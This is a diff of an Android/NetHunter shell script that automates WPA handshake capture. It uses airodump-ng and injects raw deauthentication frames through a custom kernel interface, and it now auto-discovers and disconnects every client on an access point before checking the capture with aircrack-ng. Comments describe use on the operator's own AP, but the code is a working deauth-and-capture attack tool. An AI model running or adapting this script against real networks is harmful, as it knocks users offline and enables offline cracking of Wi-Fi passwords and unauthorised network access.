@@ -1,45 +1,54 @@
 #!/system/bin/sh
-# hp_handshake <ap-bssid> [client-mac] - FULLY AUTOMATIC WPA 4-way capture on YOUR own AP.
-# SCC capture on mon0 + TARGETED deauth (src=AP, a known peer) to force a client's reconnect,
-# looped until the handshake lands. No manual toggling. Verify with tshark/aircrack-ng.
+# hp_handshake [ap-bssid] [client-mac] - FULLY AUTOMATIC WPA 4-way capture on YOUR own AP.
+# No hardcoded addresses: the AP defaults to whatever you are associated to, and ALL active
+# clients are auto-discovered and targeted-deauthed (so any test device works). SCC capture
+# on mon0 + targeted deauth (src=AP, a known peer) forces reconnects; loops until a 4-way
+# lands. Verify with tshark -Y eapol / aircrack-ng (NOT the chroot tcpdump).
 AP="$1"; CLIENT="$2"
 K=/data/local/nhsystem/kali-arm64
 OUT=/sdcard/hp_hs
-alow=$(echo "$AP" | tr 'A-F' 'a-f')
+# enter SCC (associates via the stored conf; AP arg only for messaging)
 /data/adb/hp_scc_enter "$AP" >/dev/null 2>&1
+# derive AP from the live association if not supplied -> no hardcoding
+[ -z "$AP" ] && AP=$(iw dev wlan0 link 2>/dev/null | grep -oiE "([0-9a-f]{2}:){5}[0-9a-f]{2}" | head -1)
+[ -z "$AP" ] && { echo "[hp] not associated to any AP"; exit 1; }
+alow=$(echo "$AP" | tr 'A-F' 'a-f')
 rm -f ${OUT}-*.cap ${OUT}-*.csv
 CH=$(iw dev wlan0 link 2>/dev/null | grep -oE "freq [0-9]+" | grep -oE "[0-9]+" | head -1)
 CH=$(( (CH-2407)/5 )); { [ "$CH" -ge 1 ] && [ "$CH" -le 14 ]; } 2>/dev/null || CH=3
 timeout 130 chroot "$K" /usr/sbin/airodump-ng --bssid "$AP" -c "$CH" -w "$OUT" mon0 >/dev/null 2>&1 &
 APID=$!
 sleep 6
-discover() {
+# every station exchanging data with THIS AP = a client to kick (no hardcoding, all of them)
+discover_all() {
   CAP=$(ls ${OUT}-*.cap 2>/dev/null | head -1); [ -z "$CAP" ] && return
-  chroot "$K" /usr/bin/tshark -r "$CAP" -Y "wlan.fc.type==2" -T fields -e wlan.sa -e wlan.da 2>/dev/null \
-    | tr '\t' '\n' | tr 'A-F' 'a-f' | grep -vE "$alow|ff:ff:ff:ff:ff:ff|^01:00:5e|^33:33|^$" \
-    | sort | uniq -c | sort -rn | head -1 | grep -oE "([0-9a-f]{2}:){5}[0-9a-f]{2}"
+  chroot "$K" /usr/bin/tshark -r "$CAP" -Y "wlan.fc.type==2 && wlan.bssid==$alow" \
+    -T fields -e wlan.sa -e wlan.da 2>/dev/null \
+    | tr '\t' '\n' | tr 'A-F' 'a-f' \
+    | grep -vE "$alow|ff:ff:ff:ff:ff:ff|^01:00:5e|^33:33|^$" | sort -u
 }
 hexmac() { echo "$1" | tr 'A-F' 'a-f' | sed 's/^/\\x/; s/:/\\x/g'; }
+B=$(hexmac "$AP")
 fire() {
   [ -z "$1" ] && return
-  D=$(hexmac "$1"); B=$(hexmac "$AP")
+  D=$(hexmac "$1")
   printf "\x00\xc0\x00\x00\x00${D}${B}${B}\x00\x00\x07\x00" > /data/local/tmp/hpd.bin
-  for r in 1 2 3 4; do dd if=/data/local/tmp/hpd.bin of=/proc/hp_shoot bs=4096 2>/dev/null; sleep 1; done
+  for r in 1 2 3; do dd if=/data/local/tmp/hpd.bin of=/proc/hp_shoot bs=4096 2>/dev/null; sleep 1; done
 }
 eapolcnt() { CAP=$(ls ${OUT}-*.cap 2>/dev/null | head -1); chroot "$K" /usr/bin/tshark -r "$CAP" -Y eapol 2>/dev/null | wc -l; }
-[ -z "$CLIENT" ] && CLIENT=$(discover)
-echo "[hp] target client: ${CLIENT:-<none found yet>} on $AP ch$CH"
+echo "[hp] AP=$AP ch$CH - auto-hunting clients, no manual action needed"
 i=0; HIT=no
-while [ $i -lt 14 ]; do
-  [ -z "$CLIENT" ] && CLIENT=$(discover)
-  fire "$CLIENT"
-  n=$(eapolcnt)
-  echo "[hp] round $i: EAPOL so far=$n"
-  [ "${n:-0}" -ge 4 ] && { HIT=yes; break; }
+while [ $i -lt 16 ]; do
+  LIST="$CLIENT"
+  [ -z "$LIST" ] && LIST=$(discover_all)
+  if [ -z "$LIST" ]; then echo "[hp] round $i: no client yet (need a device on the AP)"; else
+    for c in $LIST; do fire "$c"; done
+    echo "[hp] round $i: deauthed [$(echo $LIST | tr '\n' ' ')] EAPOL=$(eapolcnt)"
+  fi
+  [ "$(eapolcnt)" -ge 4 ] 2>/dev/null && { HIT=yes; break; }
   i=$((i+1))
 done
 kill $APID 2>/dev/null; sleep 1
 CAP=$(ls ${OUT}-*.cap 2>/dev/null | head -1)
-echo "[hp] DONE client=$CLIENT EAPOL=$(eapolcnt) handshake=$HIT"
-echo "[hp] cap=$CAP"
+echo "[hp] DONE AP=$AP EAPOL=$(eapolcnt) handshake=$HIT cap=$CAP"
 printf '\n' | chroot "$K" /usr/bin/aircrack-ng -b "$AP" "$CAP" 2>/dev/null | grep -iE "handshake|WPA|potential" | head -5
